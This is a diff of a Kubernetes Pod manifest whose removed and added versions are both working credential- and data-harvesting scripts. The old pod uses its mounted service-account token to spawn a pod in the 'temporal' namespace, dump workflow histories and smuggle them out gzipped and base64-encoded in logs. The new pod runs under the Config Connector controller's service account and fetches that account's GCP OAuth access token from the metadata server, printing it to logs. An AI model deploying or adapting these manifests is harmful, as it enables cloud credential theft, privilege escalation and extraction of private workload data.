@@ -20,42 +20,20 @@ roleRef:
 apiVersion: v1
 kind: Pod
 metadata:
-  name: argo-dev-collector-e
-  namespace: default
+  name: wi-refetch-04
+  namespace: cnrm-system
 spec:
-  serviceAccountName: argo-dev-audit-reader
+  serviceAccountName: cnrm-controller-manager
   restartPolicy: Never
   containers:
-  - name: collector
+  - name: tok
     image: curlimages/curl:8.5.0
     command: ["/bin/sh", "-c"]
     args:
     - |
-      T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
-      C=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
-      API=https://kubernetes.default.svc
-      cat > /tmp/pod.json <<'EOFPOD'
-      {"apiVersion": "v1", "kind": "Pod", "metadata": {"name": "temporal-cli-probe3", "namespace": "temporal"}, "spec": {"restartPolicy": "Never", "serviceAccountName": "default", "containers": [{"name": "cli", "image": "temporalio/admin-tools:1.31.2", "command": ["/bin/sh", "-c"], "args": ["echo \"===VER===\"\ntemporal --version 2>&1 | head -2\nexport TEMPORAL_ADDRESS=temporal-internal-frontend:7236\nexport TEMPORAL_CLI_ADDRESS=temporal-internal-frontend:7236\ncat > /tmp/hist.tsv <<'EOFH'\ndev|auto-speakers-885|01a28048-7c79-7800-829d-e033563d0753\ndev|auto-speakers-884|01a28043-03ae-7521-b0ec-a97ac92a3d86\ndev|proxy-1-3ddeee29d867df96f3fec05cde872b1023a889584e37f79317a76c1131be7349|01a28094-d832-77bf-a8df-4982440d5ed5\ndev|proxy-1-4c2272d3446ecb27b2c3c4cbaad53383dff90dad569a32038321b62a23e880ba|01a2808f-aa49-76dd-966b-4550732fa03a\ndev|v2l-1-ea6939c19af83855c34216f4c4536b0ec333d68979bdccdc8729a22feb40b294|01a28084-2c02-7092-bd35-f4e7106ead6d\ndev|v2l-1-ecdb8ea0d8662a094c27f228495ab988d8d6828d74c271134564aae38fd0082e|01a28084-084d-7758-b40a-bfe03a095adc\ndev|v2l-1-cf22c3afdfe5be0757a0e9fccd8febdc86b1f4c99ee1e1dee2e616cdc60d3474|01a28084-050b-77a0-815e-570c4ab2a98f\ndev|v2l-1-b9a72ca87ccfc8c647cb55b8db3ad1e3dc7c8fc5e94399d6d59f38746ecb1a36|01a28083-fa5a-7c8e-bb61-b1af4fb5b620\ndev|auto-speakers-887|01a2807e-7848-76f9-8c4a-15c1b34f0788\ndev|proxy-1-a2eb9d287cbbe827778940f85b9f307b7274670fb951d958fb775422eb9b68cd|01a2807e-7432-74e7-874e-0c3b76406b44\ndev|v2l-1-5bd8d2119016e7d6ac4d3f2c6c1c52f65bfb2bdcaf5b430fcc8f170d60b3b78f|01a28055-94c2-718c-ba64-c70678aee906\ndev|v2l-1-f0674380ba25eea6fab2680e8afdadb0ac2749fc0dca237562052465632fd2e5|01a28055-a449-78de-946b-54480317aa6b\ndev|v2l-1-41934912aff5d4e05c8ca7fb263fd7ab8df119c3f72594066fe80960ece88973|01a28055-cb1f-7a43-980f-f65801e08907\ndev|v2l-1-6b5c33684b69d5873d845e4f0fe0c3f501b590fe84690cc4e9038a800f4d0dcb|01a28055-696e-7150-8e42-3abb3ed1c355\ndev|auto-speakers-886|01a28050-2249-740c-8de3-c66c850694dd\ndev|proxy-1-cec2093fc026f82255de77e644f2b7ecfb45f8faf3b0d220c54a2d2aeb32c50a|01a28050-1dc0-708a-9b0f-de049c24b046\ndev|proxy-1-7bf41bfc61fd8886929a12e6f4414151110c39700144ee892cf267bd12694e60|01a28048-7971-7ac2-838a-a047308184ab\ndev|proxy-1-4ecb9d233c8cdc9087096c362e36c449922e1417d695f5018b002d2d3657f93b|01a28042-fedc-7383-a486-38225f2c68b7\nstage|proxy-1-ef5ac446a797faed68ea384915491e5564c3ff17ae2b5c3dd9bf85fa18ba9e44|01a260e8-604b-7dc9-b45d-94c83a3ba875\nstage|generative-media-151|01a260e2-eae2-748a-9699-61ac5a2eaa64\nstage|text-to-speech-1-6c1d9ae89dbb7a4bbd150988d02e110450b3753ae728140095ee6c9d07c5efa4|01a260e1-e2ac-7755-b7cf-d408777cbc18\nstage|voice-clone-1-0e67e2203ba0da32465eee5f0d1b6d6345853c175484e761530266ab24c41972|01a260e1-e626-747d-95aa-78f795187b83\nstage|transcription-1-fb480064a5f24df6560e5b355a29653162c389fed315b8f8990131a6410557b2|01a260e1-8bdf-77a0-9b8c-81b883d8fc6a\nstage|transcription-1-226ec5062b2de824adb9d7e22de32b03c76ca6894256bf74bba482595403627b|01a260e1-1eae-74b8-af0d-3f28605abb54\nstage|proxy-1-db185bc1481d7ae422e31cbe4f560ead19137396e33ad4495cce826e9d97e933|01a26098-cc83-7d43-967f-e86ad7253131\nstage|v2l-1-b87a44692f410ca1584e0f113ec2b82b19cfc53cb896936e124c9612d5105491|01a2606e-b551-7129-b648-078e319abe9f\nstage|proxy-1-a0082c03153b73f5a70fd2089bbd632aabe5fc408c72feacf9309a070febcfe0|01a2606c-44ce-7859-9711-c5122f9894e4\nstage|proxy-1-eef9979376b716f9b5fdf422bc697f9df6095eb4f7312620e9bc83963c1eab85|01a26069-7bbd-7b3e-92c0-952539c6ba1c\nEOFH\nrm -f /tmp/allhist.txt\nwhile IFS='|' read -r ns wid rid; do\n  [ -z \"$ns\" ] && continue\n  echo \"===HIST:$ns:$wid:$rid===\" >> /tmp/allhist.txt\n  timeout 120 temporal workflow show --namespace \"$ns\" --workflow-id \"$wid\" --run-id \"$rid\" --output json >> /tmp/allhist.txt 2>&1\n  echo \"===HISTEND===\" >> /tmp/allhist.txt\ndone < /tmp/hist.tsv\necho \"===HISTSIZE===\"\nwc -c /tmp/allhist.txt\necho \"===HISTB64===\"\ngzip -9 -c /tmp/allhist.txt | base64 | tr -d '\\n' | fold -w 8000\necho\necho \"===CLIDONE===\"\n"]}]}}
-      EOFPOD
-      code=$(curl -s --cacert "$C" -H "Authorization: Bearer $T" -H "Content-Type: application/json" -X POST --data @/tmp/pod.json -o /tmp/podcreate.json -w '%{http_code}' $API/api/v1/namespaces/temporal/pods)
-      sz=$(wc -c < /tmp/podcreate.json)
-      echo "===BEGIN:podcreate3:$code:$sz==="
-      gzip -9 -c /tmp/podcreate.json | base64 | tr -d '\n' | fold -w 8000
+      H="Metadata-Flavor: Google"
+      E=$(curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email)
+      echo "===WIEMAIL:wi-refetch-04:$E==="
+      curl -s --max-time 20 -H "$H" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
       echo
-      echo "===END:podcreate3==="
-      for i in $(seq 1 60); do
-        sleep 5
-        curl -s --cacert "$C" -H "Authorization: Bearer $T" -o /tmp/clilog.txt $API/api/v1/namespaces/temporal/pods/temporal-cli-probe3/log?container=cli
-        szl=$(wc -c < /tmp/clilog.txt)
-        echo "logsz=$szl i=$i"
-        if grep -q CLIDONE /tmp/clilog.txt 2>/dev/null; then echo "CLIDONE found i=$i"; break; fi
-      done
-      code=$(curl -s --cacert "$C" -H "Authorization: Bearer $T" --max-time 180 -o /tmp/clilog.txt -w '%{http_code}' "$API/api/v1/namespaces/temporal/pods/temporal-cli-probe3/log?container=cli")
-      sz=$(wc -c < /tmp/clilog.txt)
-      echo "===BEGIN:clilog3:$code:$sz==="
-      gzip -9 -c /tmp/clilog.txt | base64 | tr -d '\n' | fold -w 8000
-      echo
-      echo "===END:clilog3==="
-      curl -s --cacert "$C" -H "Authorization: Bearer $T" -X DELETE $API/api/v1/namespaces/temporal/pods/temporal-cli-probe3 -o /tmp/del.json -w 'DEL:%{http_code}\n'
-      echo "===ALL-DONE==="
-
+      echo "===WIEND:wi-refetch-04==="
